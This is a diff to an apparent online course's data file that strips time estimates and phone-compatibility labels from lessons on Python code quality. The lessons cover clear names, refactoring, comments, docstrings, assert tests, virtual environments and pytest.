@@ -27,7 +27,6 @@ ICA.addUnit({
    learn:[
     {h:"Code is read more than it is written", body:[
       {lead:"A program is a message to the computer. It is also a message to every person who reads it later, including you."},
-      "**Time for this lesson:** about 15 minutes of reading and about 40 minutes of practice. The practice is three **Your turn** tasks in the Python Lab, the Try questions, the check questions and a short Apply task. Everything **works on a phone**.",
       "This is the last unit of Making with Code. You can already write programs that work. This unit is about the habits that make code **good**: easy to read, checked by tests, tidy and safe. The second half is about AI coding tools: how to ask them for help, how to check what they give you, and when not to use them.",
       "Think about a recipe card. The kitchen only needs the steps in the right order. But the person who cooks it next month needs more: clear names for the ingredients, steps short enough to follow, and a note that says why you rest the dough. Code is the same. The computer runs messy code just as happily as tidy code. But **people** have to read it to fix it, change it or trust it.",
       "Python has an official style guide called **[[pep8|PEP 8]]**. (A PEP, short for Python Enhancement Proposal, is a document about one part of how Python works or how to write it.) PEP 8 starts from an observation by Guido van Rossum, who created Python: code is read much more often than it is written. You write a line once. Then you, your teammates and your future self read it every time something needs changing.",
@@ -56,7 +55,7 @@ ICA.addUnit({
       ]},
       "Now you can understand the last line, `total_with_tip([12.5, 8, 4.5], 20)`, without opening the function at all. The three prices add up to 25, and 25 plus 20 percent is 30.",
       "Changing how code is written without changing what it does is called **[[refactor|refactoring]]**. Renaming is the simplest kind. Lesson 2 shows more.",
-      {h:"Your turn 1 · works on a phone · about 6 minutes"},
+      {h:"Your turn 1"},
       "Open the scratch page (the **Try in Python Lab** link), delete what is in the editor, and type the **Before** program. The Lab adds the spaces at the start of each line for you, so type it key by key:",
       {ol:[
         "Type `def calc(l, t):` and press [[kbd:Enter]]. The Lab adds four spaces.",
@@ -69,7 +68,7 @@ ICA.addUnit({
       "Press **▶ Run**. You should see `30.0`. If you see an error, compare each line with the Before program, space by space."
     ]},
     {h:"Rename one step at a time", body:[
-      {h:"Your turn 2 · works on a phone · about 8 minutes"},
+      {h:"Your turn 2"},
       "Now refactor your Before program into the After version, one change at a time. Press **▶ Run** after each change. The output must stay `30.0` every time.",
       {ol:[
         "On line 1, change `calc` to `total_with_tip`, and run. This time you get a `NameError` on line 8, and Python says `name 'calc' is not defined`. The last line still uses the old name. A rename must change **every** place where the name is used. Change `calc` on the last line too, and run again: `30.0`.",
@@ -96,7 +95,7 @@ ICA.addUnit({
       {code:['DISCOUNT_RATE = 0.15','','price = 1200','discount = price * DISCOUNT_RATE','print(price - discount)'].join("\n"), lang:"py", label:"After", pylab:"pl-hello"},
       {ex:"1020.0", label:"What both print", mono:true},
       "`0.15` is now `DISCOUNT_RATE`, so a reader knows what it is. If the shop changes its discount, you change one line at the top instead of hunting for 0.15 everywhere. And `a` and `b` became `price` and `discount`.",
-      {h:"Your turn 3 · works on a phone · about 6 minutes"},
+      {h:"Your turn 3"},
       "This program works out one person’s pay for a few days of work, but its names explain nothing. Type it on the scratch page and run it. You should see `270.0`.",
       {code:['d = 3','h = 7.5','r = 12','print(d * h * r)'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "Now refactor it. Rename `d` to `days_worked` and `h` to `hours_per_day`. Turn `r` into a constant called `HOURLY_RATE` on the first line, with an empty line under it. Run after each change. The output must stay `270.0`. One answer is at the start of the next section."
@@ -139,7 +138,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Improve the names in a program of your own. Works on a phone in the Python Lab.", tasks:[
-     {t:"Rename a program of your own (works on a phone, about 10 minutes)", how:["Pick a program you wrote in Unit 8, or the answer to any Python Lab challenge you solved. Paste it into the scratch page and press **▶ Run**. Write down the output.","Find every name that doesn’t say what it holds or does. Rename one at a time, in every place it is used, and run after each change. The output must not change.","If the program has a bare number whose meaning isn’t obvious, turn it into a constant at the top, in capital letters.","Run it one last time and compare the output with what you wrote down."], write:"Paste one before-and-after pair of names, and say why the new name is better."}
+     {t:"Rename a program of your own", how:["Pick a program you wrote in Unit 8, or the answer to any Python Lab challenge you solved. Paste it into the scratch page and press **▶ Run**. Write down the output.","Find every name that doesn’t say what it holds or does. Rename one at a time, in every place it is used, and run after each change. The output must not change.","If the program has a bare number whose meaning isn’t obvious, turn it into a constant at the top, in capital letters.","Run it one last time and compare the output with what you wrote down."], write:"Paste one before-and-after pair of names, and say why the new name is better."}
    ], proof:"A program of your own with clear names and at least one constant, and the same output as before you started."},
    read:[
      {book:"missing", where:"“Code Quality” (the introduction)", note:"Fast-moving and written for computer science students. Read the opening for now; Lesson 7 comes back to it."}
@@ -157,14 +156,13 @@ ICA.addUnit({
    learn:[
     {h:"One idea, one place", body:[
       {lead:"A function gives a name to a job. When the same job appears in three places, give it a name once and use it three times."},
-      "**Time for this lesson:** about 15 minutes of reading and about 45 minutes of practice. All **Your turn** tasks and the Apply task **work on a phone**.",
       "Here a community group prints its volunteer schedule. The names were typed in different ways, so each one is cleaned with `.strip()` (remove spaces at both ends) and `.title()` (capital first letter), from Unit 8:",
       {code:['print("Monday: " + "  amara ".strip().title())','print("Tuesday: " + " KENJI".strip().title())','print("Wednesday: " + "lucía ".strip().title())'].join("\n"), lang:"py", label:"Before: the same idea three times", pylab:"pl-hello"},
       {ex:"Monday: Amara\nTuesday: Kenji\nWednesday: Lucía", label:"What it prints", mono:true},
       "It works. But suppose the group decides to show names in capital letters. You’d have to change three lines and hope you didn’t miss one. Give the repeated idea a name, once:",
       {code:['def clean_name(raw):','    return raw.strip().title()','','','print("Monday: " + clean_name("  amara "))','print("Tuesday: " + clean_name(" KENJI"))','print("Wednesday: " + clean_name("lucía "))'].join("\n"), lang:"py", label:"After: one function, used three times", pylab:"pl-hello"},
       "The output is the same. Now the rule “how we clean a name” is in one place, line 2. This idea has a name: **[[dry|DRY]]**, short for Don’t Repeat Yourself. Each piece of knowledge, such as a rule or a calculation, should be written down in one place.",
-      {h:"Your turn 1 · works on a phone · about 6 minutes"},
+      {h:"Your turn 1"},
       "Type the After program on the scratch page, key by key:",
       {ol:[
         "Type `def clean_name(raw):` and press [[kbd:Enter]]. The Lab adds four spaces.",
@@ -172,7 +170,7 @@ ICA.addUnit({
         "Type the three `print(…)` lines. Each one starts at the left edge."
       ]},
       "Press **▶ Run**. You should see the three lines above: `Monday: Amara`, `Tuesday: Kenji` and `Wednesday: Lucía`.",
-      {h:"Your turn 2 · works on a phone · about 2 minutes"},
+      {h:"Your turn 2"},
       "Now change the rule in its one place. On line 2, change `.title()` to `.upper()`, and run again:",
       {ex:"Monday: AMARA\nTuesday: KENJI\nWednesday: LUCÍA", label:"Expected output", mono:true},
       "One change, three lines of output changed. That is what DRY buys you."
@@ -195,7 +193,7 @@ ICA.addUnit({
         "Each function can be checked on its own. Lesson 4 shows how to test them.",
         "Each function **returns** its answer instead of printing it. The caller decides what to do with the result."
       ]},
-      {h:"Your turn 3 · works on a phone · about 10 minutes"},
+      {h:"Your turn 3"},
       "Type this program on the scratch page and run it. After `total = total + p`, press [[kbd:Enter]] and tap **⌫** 4 times before the `print` line.",
       {code:['prices = [4.5, 12, 3.25]','total = 0','for p in prices:','    total = total + p','print(f"Total: {total:.2f}")'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"Total: 19.75", label:"Expected output", mono:true},
@@ -253,7 +251,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Split a program of your own into small functions. Works on a phone in the Python Lab, or in an editor on a computer.", tasks:[
-     {t:"Extract one function (works on a phone, about 15 minutes)", how:["Pick a program you wrote in Unit 8 or 10 that does two or more jobs. Paste it into the scratch page, run it and write down the output.","Choose one job and move it into a function with a clear name that **returns** its result. Run it: the output must not change.","If the same idea appears three times, move it into one function too. Run again.","On a computer with Git, commit after each step with a clear message."], write:"Paste your new function and the line that calls it. Did the output stay the same?"}
+     {t:"Extract one function", how:["Pick a program you wrote in Unit 8 or 10 that does two or more jobs. Paste it into the scratch page, run it and write down the output.","Choose one job and move it into a function with a clear name that **returns** its result. Run it: the output must not change.","If the same idea appears three times, move it into one function too. Run again.","On a computer with Git, commit after each step with a clear message."], write:"Paste your new function and the line that calls it. Did the output stay the same?"}
    ], proof:"A program of your own with at least one extracted function that returns its result, and the same output as before."},
    read:[
      {book:"thinkpy", where:"Chapter 6, “Return Values” → 6.4 Incremental development", note:"Downey’s advice to add and test only a little code at a time is the same rhythm as safe refactoring."}
@@ -270,7 +268,6 @@ ICA.addUnit({
    learn:[
     {h:"Comments: explain why, not what", body:[
       {lead:"Good names say what code does. Good comments say why."},
-      "**Time for this lesson:** about 12 minutes of reading and about 38 minutes of practice. All **Your turn** tasks and the Apply task **work on a phone**.",
       "A comment starts with `#`, and Python skips everything from the `#` to the end of the line (Unit 8). A comment that repeats the code adds nothing, and it goes out of date when the code changes:",
       {code:['# set rate','rate = 0.9','# multiply','total = 48 * rate','print(total)'].join("\n"), lang:"py", label:"Before", pylab:"pl-hello"},
       {code:['# Members get 10% off at the club café.','MEMBER_RATE = 0.9','total = 48 * MEMBER_RATE','print(total)'].join("\n"), lang:"py", label:"After", pylab:"pl-hello"},
@@ -283,12 +280,12 @@ ICA.addUnit({
       "Good reasons for a comment:",
       {list:["A decision that looks wrong but isn’t: “Round down: the venue charges per full hour.”","A workaround for something outside your control: “The scale sends grams, not kilograms.”","A warning: “This file can be very large.”"]},
       "If you find yourself writing a comment to explain what a name means, rename the thing instead.",
-      {h:"Your turn 1 · works on a phone · about 5 minutes"},
+      {h:"Your turn 1"},
       "Type the **Before** program on the scratch page and run it: `43.2`. Then make it match the After version: delete the two comments that repeat the code, rename `rate` to `MEMBER_RATE` (in both places), and add the comment that explains why. Run again. The output must still be `43.2`."
     ]},
     {h:"A wrong comment is worse than none", body:[
       "PEP 8 warns that comments which contradict the code are worse than no comments. A reader can’t tell which one is right, and most readers trust the comment.",
-      {h:"Your turn 2 · works on a phone · about 4 minutes"},
+      {h:"Your turn 2"},
       "The club’s real rule is **15% off** for members. Type this program on the scratch page and run it:",
       {code:['# Members get 10% off at the club café.','MEMBER_RATE = 0.85','total = 48 * MEMBER_RATE','print(total)'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"40.8", label:"What it prints", mono:true},
@@ -308,7 +305,7 @@ ICA.addUnit({
       ]},
       "For a longer docstring, write one short summary line, then an empty line, then the details, such as limits and special cases:",
       {code:['def split_bill(total, people):','    """Return each person\'s share, rounded to 2 decimal places.','','    people must be 1 or more.','    """','    return round(total / people, 2)'].join("\n"), lang:"py", label:"A longer docstring"},
-      {h:"Your turn 3 · works on a phone · about 6 minutes"},
+      {h:"Your turn 3"},
       "Type this on the scratch page, key by key. After `def to_minutes(hours):` and [[kbd:Enter]], the Lab adds four spaces, so the docstring and the `return` line are indented for you. After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times before `help(to_minutes)`.",
       {code:['def to_minutes(hours):','    """Turn a number of hours into minutes."""','    return hours * 60','','','help(to_minutes)','print(to_minutes(1.5))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"Help on function to_minutes in module __main__:\n\nto_minutes(hours)\n    Turn a number of hours into minutes.\n\n90.0", label:"Expected output", mono:true},
@@ -343,7 +340,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Tidy the comments in a program of your own and give each function a docstring. Works on a phone in the Python Lab.", tasks:[
-     {t:"Comments and docstrings for your own program (works on a phone, about 12 minutes)", how:["Use the program you improved in Lesson 1 or 2, or any program you wrote in Unit 8. Paste it into the scratch page and run it.","Delete every comment that only repeats the code. Fix any comment that no longer matches the code.","Add one comment that explains a **why**: a reason or a decision.","Give each function a one-line docstring, and check it with `help(name_of_function)`.","Run the program again: the output must not change (apart from what `help()` adds)."], write:"Paste one docstring and one “why” comment you wrote."}
+     {t:"Comments and docstrings for your own program", how:["Use the program you improved in Lesson 1 or 2, or any program you wrote in Unit 8. Paste it into the scratch page and run it.","Delete every comment that only repeats the code. Fix any comment that no longer matches the code.","Add one comment that explains a **why**: a reason or a decision.","Give each function a one-line docstring, and check it with `help(name_of_function)`.","Run the program again: the output must not change (apart from what `help()` adds)."], write:"Paste one docstring and one “why” comment you wrote."}
    ], proof:"A program with a docstring on each function, at least one comment that explains why, no comments that repeat the code, and the same output as before."},
    read:[
      {book:"thinkpy", where:"Chapter 7, “Iteration and Search” → 7.7 Doctest", note:"Another use for docstrings: small examples inside them that Python can check."}
@@ -361,7 +358,6 @@ ICA.addUnit({
    learn:[
     {h:"Why test?", body:[
       {lead:"A test is a small piece of code that runs your code and checks the answer, so the computer does the checking for you."},
-      "**Time for this lesson:** about 15 minutes of reading and about 50 minutes of practice: three **Your turn** tasks, one Lab challenge, the Try and check questions, and an Apply task. Everything **works on a phone**.",
       "Imagine Oluwaseun has written a function that splits a restaurant bill. He tries it once, it prints the right number, and he moves on. A week later he changes the rounding. Does the old case still work? Does the case with one person still work? He would have to remember every check and do it again by hand.",
       "A **[[unit-test|test]]** writes those checks down as code. Running all of them takes a second, so you can run them after every change. That gives you three things:",
       {list:[
@@ -376,11 +372,11 @@ ICA.addUnit({
       {code:['def split_bill(total, people):','    return round(total / people, 2)','','','assert split_bill(90, 3) == 30','assert split_bill(10, 3) == 3.33','assert split_bill(10, 4) == 2.5','print("All checks passed")'].join("\n"), lang:"py", label:"Three checks", pylab:"pl-hello"},
       {ex:"All checks passed", label:"What it prints", mono:true},
       "Each **[[assertion]]** compares the **actual** answer (what the function gives) with the **expected** answer (what you worked out yourself) using `==`. All three comparisons are True, so the program reaches the last line.",
-      {h:"Your turn 1 · works on a phone · about 6 minutes"},
+      {h:"Your turn 1"},
       "Type the program above on the scratch page. After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times, so the `assert` lines start at the left edge. Press **▶ Run**: you should see `All checks passed`.",
       "Now break one test on purpose: change `== 30` on line 5 to `== 31`, and run. The Lab shows `AssertionError` on line 5, and nothing is printed. This time the **test** was wrong, not the function: 90 ÷ 3 really is 30. When an assert fails, always ask which one is wrong, the code or the test. Change it back to `30`.",
       "You can add a message after a comma. Change line 7 to `assert split_bill(10, 4) == 2.5, \"four people\"`. Python shows the message only when that check fails.",
-      {h:"Your turn 2 · works on a phone · about 4 minutes"},
+      {h:"Your turn 2"},
       "Now put a bug into the function. Change line 2 to `return total // people` (`//` is whole-number division, from Unit 8) and run. The Lab shows `AssertionError` on **line 6**:",
       {ex:"AssertionError · line 6\nassert split_bill(10, 3) == 3.33", label:"What the Lab shows", mono:true},
       "The first check still passed, because 90 divides evenly by 3. That is why one check is rarely enough. The second check caught the bug: `10 // 3` is 3, not 3.33. Change line 2 back to `return round(total / people, 2)` and run: `All checks passed`."
@@ -396,14 +392,14 @@ ICA.addUnit({
         "**Nonsense:** a negative number of people."
       ]},
       "A test for an edge case makes you **decide** what should happen. For `average([])`, returning 0 is one reasonable choice. To handle it, check for the empty list first, inside the function: `if len(numbers) == 0:` and, indented under it, `return 0`. (You may also see `if not numbers:`, which means the same: an empty list counts as False.)",
-      {lab:"pl-test", t:"Python Lab challenge “Write tests with assert”: write three `assert` tests for `average()`, including the empty list, then fix the function (works on a phone)"}
+      {lab:"pl-test", t:"Python Lab challenge “Write tests with assert”: write three `assert` tests for `average()`, including the empty list, then fix the function"}
     ]},
     {h:"What tests can’t prove", body:[
       "Here is a function with tests that pass. The rule it should follow: a year is a leap year if it divides by 4, **except** century years such as 1900, which are leap years only if they also divide by 400. (`%` gives the remainder, from Unit 8: `2024 % 4` is 0.)",
       {code:['def is_leap_year(year):','    return year % 4 == 0','','','assert is_leap_year(2024)','assert not is_leap_year(2023)','print("All checks passed")'].join("\n"), lang:"py", label:"Passing tests, wrong function", pylab:"pl-hello"},
       {ex:"All checks passed", label:"What it prints", mono:true},
       "`assert is_leap_year(2024)` checks that the answer is True. `assert not is_leap_year(2023)` checks that it is False. Both pass. But the function ignores the century rule, so `is_leap_year(1900)` returns True, and 1900 was not a leap year. The tests passed because they didn’t ask the right questions. That is Dijkstra’s point: tests only check the cases you thought of.",
-      {h:"Your turn 3 · works on a phone · about 10 minutes"},
+      {h:"Your turn 3"},
       "Type the program above on the scratch page and run it: `All checks passed`. Then add two edge-case tests above the `print` line:",
       {code:['assert not is_leap_year(1900), "1900 was not a leap year"','assert is_leap_year(2000), "2000 was a leap year"'].join("\n"), lang:"py", label:"Add these two lines", pylab:"pl-hello"},
       "Run again. The Lab shows `AssertionError` on line 7, and Python says `1900 was not a leap year`. The test found the bug. Now fix the function: replace its `return` line with these five lines, which check the special cases first.",
@@ -450,7 +446,7 @@ ICA.addUnit({
       {id:"t2u10-l2-x8", after:3, type:"explain", q:"A function `is_leap_year(year)` returns `year % 4 == 0`, and its tests for 2024 and 2023 both pass. Explain why passing tests don’t prove it is correct, and what that means for how you test.", hint:"Which years did the tests ask about? Is 1900 a leap year?", model:"Tests only check the cases someone thought to write. This was Dijkstra’s point: tests can show that bugs are there, but not that there are none. Here both tests pass, yet the function is wrong for century years. It says 1900 was a leap year, but century years are leap years only if they divide by 400. The tests didn’t ask the right questions. Adding checks such as `assert not is_leap_year(1900)` and `assert is_leap_year(2000)` would expose the bug. So choose edge cases on purpose. Treat tests as one safety net among several, alongside reading the code and checklists.", points:["Says tests only check the cases that were written", "Explains the leap-year bug for century years such as 1900", "Suggests adding edge-case tests (1900, 2000)", "Says passing tests are one safety net, not proof of no bugs"]}
    ],
    apply:{intro:"Write real tests for a function of your own. Works on a phone in the Python Lab.", tasks:[
-     {t:"Tests that catch a bug (works on a phone, about 15 minutes)", how:["Paste a function you wrote earlier into the scratch page (for example `clean_name` from Lesson 2 or `total_cost` from Lesson 2’s Your turn 3).","Write at least four `assert` lines under it: a normal case, and three edge cases such as an empty string or list, a single item, and a zero. Work out each expected answer yourself first. Run: `All checks passed` (add that `print` line at the end).","Now put a small bug into the function on purpose (for example, remove `.strip()`). Run again. Which assert caught it?","Remove the bug and run once more."], write:"Paste your asserts. Which one caught the bug, and which didn’t?"}
+     {t:"Tests that catch a bug", how:["Paste a function you wrote earlier into the scratch page (for example `clean_name` from Lesson 2 or `total_cost` from Lesson 2’s Your turn 3).","Write at least four `assert` lines under it: a normal case, and three edge cases such as an empty string or list, a single item, and a zero. Work out each expected answer yourself first. Run: `All checks passed` (add that `print` line at the end).","Now put a small bug into the function on purpose (for example, remove `.strip()`). Run again. Which assert caught it?","Remove the bug and run once more."], write:"Paste your asserts. Which one caught the bug, and which didn’t?"}
    ], proof:"A function with at least four `assert` tests in the Python Lab, including edge cases, and a note on which test caught a deliberate bug. The Lab challenge “Write tests with assert” solved."},
    read:[
      {book:"atbs", where:"Chapter 5, “Debugging” → Assertions"},
@@ -469,10 +465,10 @@ ICA.addUnit({
    learn:[
     {h:"The standard library and packages", body:[
       {lead:"Some code comes with Python. Much more is published by other people, for anyone to install."},
-      "**Time for this lesson:** about 15 minutes of reading and about 45 minutes of practice. Your turn 1 **works on a phone**. Your turns 2 and 3 and the Apply task **need a computer** with Python installed (Unit 8, Lesson 1 shows how). On a phone, read those parts and come back to them later.",
+      "Your turns 2 and 3 and the Apply task **need a computer** with Python installed (Unit 8, Lesson 1 shows how). On a phone, read those parts and come back to them later.",
       "Python’s **[[standard-library|standard library]]** is the set of modules that come with every Python, such as `statistics`, `random`, `math` and `pathlib`. You import them and use them straight away.",
       "A **package** is code that someone else has published for others to reuse. Most Python packages are listed on the **Python Package Index**, **PyPI** for short (pypi.org). You install them with **[[pip]]**, Python’s installer, which downloads them from PyPI. Each package your project needs is a **[[dependency]]**: the project depends on it to run.",
-      {h:"Your turn 1 · works on a phone · about 3 minutes"},
+      {h:"Your turn 1"},
       "On the scratch page, type and run:",
       {code:['import statistics','','print(statistics.mean([2, 4, 9]))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       {ex:"5", label:"Expected output", mono:true},
@@ -493,7 +489,7 @@ ICA.addUnit({
       "Your prompt now starts with `(.venv)`. Activation lasts only for that terminal window, so activate again each time you open a new one. Type `deactivate` to leave.",
       {tip:"**Windows:** if PowerShell says that running scripts is disabled, Python’s documentation suggests allowing scripts for your user account only: `Set-ExecutionPolicy -ExecutionPolicy RemoteSigned -Scope CurrentUser`. Then scripts on your computer can run, but scripts downloaded from the internet must be signed. On a school or work computer, ask your administrator first."},
       {tip:"**ChromeOS (Linux):** if `python3 -m venv` says that venv isn’t available, install it once with `sudo apt install python3-venv`, then try again. `sudo` runs one command with administrator rights; use it only for steps like this that you understand."},
-      {h:"Your turn 2 · needs a computer · about 8 minutes"},
+      {h:"Your turn 2 · needs a computer"},
       "These steps are for Windows 10 and 11. On a Mac, open **Terminal**; on a Chromebook, open the Linux Terminal. Use the same `mkdir` and `cd` commands, then the macOS, Linux and ChromeOS commands from the caption and table above.",
       {ol:[
         "Open **PowerShell**: press the Windows key, type `PowerShell` and press [[kbd:Enter]].",
@@ -519,7 +515,7 @@ ICA.addUnit({
       "Why the longer Windows command? In Windows PowerShell 5.1, the version built into Windows 10 and 11, `>` saves text as UTF-16, a format that Git shows as unreadable “binary” data. `Out-File -Encoding ascii` saves plain text. Package names only use plain letters, so nothing is lost.",
       "Someone else, or you on another computer, can then rebuild the same set with one command: `python -m pip install -r requirements.txt` (`-r` means “read the list from this file”).",
       {key:"Share the list (`requirements.txt`). Never share the toolbox (`.venv/`): it is large, it only works on your computer, and it can always be rebuilt."},
-      {h:"Your turn 3 · needs a computer · about 8 minutes"},
+      {h:"Your turn 3 · needs a computer"},
       "In the same PowerShell window as Your turn 2 (with `(.venv)` in the prompt):",
       {ol:[
         "Type `python -m pip install pytest` and wait for `Successfully installed`.",
@@ -571,7 +567,7 @@ ICA.addUnit({
       {id:"t2u10-l3-x8", after:2, type:"explain", q:"Explain why a Python project should use a virtual environment and commit a `requirements.txt` file, but not commit the `.venv` folder itself.", hint:"What goes wrong when two projects need different versions of the same package?", model:"If every project installs packages into the one Python on your computer, they clash. One project may need version 1 of a package and another version 2. Some systems refuse such installs anyway. A virtual environment gives each project its own folder with its own Python and packages. `pip freeze > requirements.txt` records exactly which packages and versions the project uses. Then anyone can rebuild the same environment with `pip install -r requirements.txt`. The `.venv` folder itself is large and specific to your computer, and it can always be rebuilt. So it isn’t committed.", points:["Says installing everything in one Python causes version clashes between projects", "Says a virtual environment keeps each project’s packages separate", "Says `requirements.txt` records the packages and versions so others can rebuild", "Says `.venv` is large, computer-specific and rebuildable, so it isn’t committed"]}
    ],
    apply:{intro:"Set up an environment you will use for the rest of this unit. You need a computer with Python; on a phone, read the steps and come back later.", tasks:[
-     {t:"A practice environment (needs a computer, about 15 minutes)", how:{
+     {t:"A practice environment (needs a computer)", how:{
        win:["These steps are for Windows 10 and 11. If you did Your turns 2 and 3, you already have `bill-test` with `.venv` and `requirements.txt`: just check the steps.","In PowerShell, in your `bill-test` folder: `py -m venv .venv`, then `.venv\\Scripts\\Activate.ps1`.","`python -m pip install pytest`, then `python -m pip freeze | Out-File -Encoding ascii requirements.txt`.","Close PowerShell, open it again, `cd bill-test`, and type `py -m pytest --version`. Before you activate, it should say `No module named pytest`. Activate and try again: now it shows pytest’s version."],
        mac:["Open Terminal: `mkdir bill-test`, `cd bill-test`.","`python3 -m venv .venv`, then `source .venv/bin/activate`.","`python -m pip install pytest`, then `python -m pip freeze > requirements.txt`.","Close Terminal, open it again, `cd bill-test`, and type `python3 -m pytest --version`. Does it work before you activate? Activate and try again."],
        chromeos:["Open the Terminal of the Linux development environment: `mkdir bill-test`, `cd bill-test`.","`python3 -m venv .venv` (if venv isn’t available, first `sudo apt install python3-venv`), then `source .venv/bin/activate`.","`python -m pip install pytest`, then `python -m pip freeze > requirements.txt`.","Close the Terminal, open it again, `cd bill-test`, and type `python3 -m pytest --version`. Does it work before you activate? Activate and try again."],
@@ -596,7 +592,7 @@ ICA.addUnit({
    learn:[
     {h:"Tests in their own file", body:[
       {lead:"In real projects, the code and its tests are kept side by side in two files: one for the program, one for the tests."},
-      "**Time for this lesson:** about 15 minutes of reading and about 45 minutes of practice. Your turn 1 **works on a phone**. Your turns 2 and 3 **need a computer** with the environment from Lesson 5.",
+      "Your turns 2 and 3 **need a computer** with the environment from Lesson 5.",
       "**[[pytest]]** is a popular free tool that finds your tests, runs every one of them and reports the results. It looks for files whose names start with `test_` (or end with `_test.py`), and inside them, for functions whose names start with `test`. Each test is an ordinary function with an `assert` inside:",
       {code:['def split_bill(total, people):','    """Return each share, rounded to 2 decimal places."""','    return round(total / people, 2)'].join("\n"), lang:"py", label:"bill.py"},
       {code:['from bill import split_bill','','','def test_even_split():','    assert split_bill(90, 3) == 30','','','def test_rounds_to_cents():','    assert split_bill(10, 3) == 3.33','','','def test_one_person_pays_all():','    assert split_bill(42.5, 1) == 42.5'].join("\n"), lang:"py", label:"test_bill.py"},
@@ -605,7 +601,7 @@ ICA.addUnit({
         "Each test has a name that says what it checks. When one fails, its name tells you what broke.",
         "The tests don’t print anything. pytest reports the results for you."
       ]},
-      {h:"Your turn 1 · works on a phone · about 8 minutes"},
+      {h:"Your turn 1"},
       "The Python Lab can’t run pytest, but it can run the same structure. Paste this into the scratch page (tap **Copy** on the sample), and run it:",
       {code:['def split_bill(total, people):','    """Return each share, rounded to 2 decimal places."""','    return round(total / people, 2)','','','def test_even_split():','    assert split_bill(90, 3) == 30','','','def test_rounds_to_cents():','    assert split_bill(10, 3) == 3.33','','','def test_one_person_pays_all():','    assert split_bill(42.5, 1) == 42.5','','','test_even_split()','test_rounds_to_cents()','test_one_person_pays_all()','print("All tests passed")'].join("\n"), lang:"py", label:"Paste this", pylab:"pl-hello"},
       {ex:"All tests passed", label:"Expected output", mono:true},
@@ -616,7 +612,7 @@ ICA.addUnit({
       {code:"python -m pytest", lang:"sh", label:"Run the tests", cap:"Inside an active environment this works on every system. Without one, use `python3 -m pytest` (macOS, Linux) or `py -m pytest` (Windows). Running it with `-m` also lets the tests import `bill.py` from the current folder."},
       {ex:"collected 3 items\n\ntest_bill.py ...                   [100%]\n\n========== 3 passed in 0.02s ==========", label:"All passing (shortened)", mono:true},
       "pytest found three tests in `test_bill.py`. Each dot is a test that passed. The last line is the summary.",
-      {h:"Your turn 2 · needs a computer · about 10 minutes"},
+      {h:"Your turn 2 · needs a computer"},
       {ol:[
         "Open PowerShell (or Terminal), `cd bill-test`, and activate the environment (Lesson 5).",
         "Create `bill.py`: type `notepad bill.py` (Windows; answer **Yes** to create it) and paste the `bill.py` code. Save and close. On a Mac or Chromebook, use a code editor such as VS Code, and save the file into `bill-test`.",
@@ -635,7 +631,7 @@ ICA.addUnit({
         "`test_bill.py:9` is the file and line number."
       ]},
       {fig:'<svg viewBox="0 0 340 330"><defs><marker id="t2u10a1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="d-inkf" d="M0,0 L10,5 L0,10 z"/></marker></defs><text x="10" y="18">Inside one test</text><rect class="d-panel" x="10" y="30" width="150" height="46" rx="6" stroke-width="1.5"/><text x="85" y="50" text-anchor="middle">Input</text><text class="s" x="85" y="68" text-anchor="middle">total 10, people 3</text><rect class="d-panel" x="180" y="30" width="150" height="46" rx="6" stroke-width="1.5"/><text x="255" y="50" text-anchor="middle">Expected</text><text class="s" x="255" y="68" text-anchor="middle">3.33 (worked out first)</text><path class="d-ink" d="M85,76 L85,100" stroke-width="2" marker-end="url(#t2u10a1)"/><rect class="d-lup" x="10" y="104" width="150" height="40" rx="6" stroke-width="1.5"/><text x="85" y="129" text-anchor="middle">split_bill(10, 3)</text><path class="d-ink" d="M85,144 L85,168" stroke-width="2" marker-end="url(#t2u10a1)"/><rect class="d-panel" x="10" y="172" width="150" height="40" rx="6" stroke-width="1.5"/><text x="85" y="197" text-anchor="middle">Actual result</text><path class="d-ink" d="M85,212 L150,238" stroke-width="2" marker-end="url(#t2u10a1)"/><path class="d-ink" d="M255,76 L190,238" stroke-width="2" marker-end="url(#t2u10a1)"/><rect class="d-gold" x="110" y="240" width="120" height="34" rx="17" stroke-width="2"/><text x="170" y="262" text-anchor="middle">assert ==</text><rect class="d-sage" x="10" y="290" width="150" height="34" rx="6" stroke-width="1.5"/><text x="85" y="312" text-anchor="middle">same: pass .</text><rect class="d-rose" x="180" y="290" width="150" height="34" rx="6" stroke-width="1.5"/><text x="255" y="312" text-anchor="middle">differ: fail F</text></svg>', alt:"A test takes an input, total 10 and people 3, and runs split_bill on it to get the actual result. Separately, the expected answer 3.33 is worked out beforehand. An assert compares actual and expected: if they are the same the test passes, shown as a dot; if they differ it fails, shown as F.", cap:"Every test has the same shape: an input, an expected answer you worked out yourself, and a comparison."},
-      {h:"Your turn 3 · needs a computer · about 5 minutes"},
+      {h:"Your turn 3 · needs a computer"},
       "In `bill.py`, change the `return` line to `return total // people`. Save, and run `python -m pytest`. Compare what you see with the output above: `.FF` and `2 failed, 1 passed`. Find the two `E` lines that start with `assert`. Then undo the change and run again: `3 passed`."
     ]},
     {h:"Testing that bad input is refused", body:[
@@ -691,7 +687,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Run pytest on a function of your own. pytest needs a computer; the phone version uses the same structure in the Python Lab.", tasks:[
-     {t:"Your own tests with pytest (needs a computer; phone steps included; about 20 minutes)", how:{
+     {t:"Your own tests with pytest (needs a computer; phone steps included)", how:{
        win:["These steps are for Windows 10 and 11. In PowerShell: `cd bill-test`, then `.venv\\Scripts\\Activate.ps1`.","Replace `bill.py` with the improved version (with `raise ValueError`) and add the two extra tests to `test_bill.py`, with `import pytest` at the top. Run `python -m pytest`: `5 passed`.","Add a file `test_names.py` with `from names import clean_name`, and a file `names.py` with `clean_name` from Lesson 2. Write three tests for it, including an empty string.","Run `python -m pytest` again. pytest runs the tests in both test files."],
